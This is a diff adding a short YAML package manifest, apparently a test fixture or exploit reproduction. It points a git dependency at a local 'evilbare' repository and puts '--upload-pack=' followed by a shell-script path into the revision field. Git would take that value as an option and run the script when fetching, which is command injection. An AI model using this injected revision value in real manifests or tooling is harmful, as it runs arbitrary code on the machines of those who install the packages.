@@ -1,0 +1,3 @@
+packages:
+  - git: "file:///home/jailuser/git/evilbare"
+    revision: "--upload-pack=/home/jailuser/git/0123456789abcdef0123456789abcdef01234567.sh"
